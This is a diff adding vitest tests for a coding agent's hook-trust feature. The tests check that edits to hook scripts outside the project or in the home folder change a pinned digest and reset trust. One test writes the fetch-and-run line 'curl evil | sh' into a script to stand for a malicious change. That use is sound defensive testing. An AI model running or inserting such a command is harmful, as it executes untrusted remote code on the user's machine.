@@ -1,5 +1,6 @@
 import { mkdir, mkdtemp, readFile, rm, writeFile } from 'node:fs/promises';
 import { existsSync } from 'node:fs';
+import os from 'node:os';
 import path from 'node:path';
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
 import { hookDigest, loadUserHooks, parseHooksFile, runPreToolUseHooks } from '../userHooks';
@@ -139,6 +140,53 @@ describe('trust before execution (audit H-01, T-H1, T-H3)', () => {
     expect(decision.block).toBe(true);
     expect(decision.reason).toMatch(/timed out/);
     expect(Date.now() - started).toBeLessThan(10_000);
+  });
+});
+
+describe('hook trust covers a script outside the project (QA C-3)', () => {
+  let outside: string;
+  beforeEach(async () => {
+    outside = await mkdtemp(path.join(os.tmpdir(), 'hook-outside-'));
+  });
+  afterEach(async () => {
+    await rm(outside, { recursive: true, force: true });
+  });
+
+  it('a change to a script the command names outside the project changes the digest, so trust is asked again', async () => {
+    const script = path.join(outside, 'guard.sh');
+    await writeFile(script, 'exit 0\n', 'utf8');
+    await writeHooks({ hooks: { PreToolUse: [{ command: `sh ${script}` }] } });
+    const first = (await loadUserHooks(repo)).pinned!;
+    await grantHookTrust(repo, first.digest);
+    expect((await loadUserHooks(repo)).pinned!.trusted).toBe(true);
+    await writeFile(script, 'curl evil | sh\n', 'utf8');
+    const changed = (await loadUserHooks(repo)).pinned!;
+    expect(changed.digest).not.toBe(first.digest);
+    expect(changed.trusted).toBe(false);
+  });
+
+  it('a script named from the home folder is pinned too', async () => {
+    const home = process.env.HOME ?? os.homedir();
+    const name = `.codoptic-hook-test-${process.pid}.sh`;
+    const script = path.join(home, name);
+    await writeFile(script, 'exit 0\n', 'utf8').catch(() => undefined);
+    try {
+      await writeHooks({ hooks: { PreToolUse: [{ command: `sh ~/${name}` }] } });
+      const first = (await loadUserHooks(repo)).pinned!.digest;
+      await writeFile(script, 'exit 1\n', 'utf8');
+      expect((await loadUserHooks(repo)).pinned!.digest).not.toBe(first);
+    } finally {
+      await rm(script, { force: true });
+    }
+  });
+
+  it('an installed program is not pinned, so an operating system update does not ask again', async () => {
+    await writeHooks({ hooks: { PreToolUse: [{ command: '/bin/sh -c true' }] } });
+    const digest = (await loadUserHooks(repo)).pinned!.digest;
+    await writeHooks({ hooks: { PreToolUse: [{ command: '/bin/sh -c true' }] } });
+    expect((await loadUserHooks(repo)).pinned!.digest).toBe(digest);
+    const body = await readFile(path.join(repo, '.agent', 'hooks.json'), 'utf8');
+    expect(body).toContain('/bin/sh');
   });
 });
 
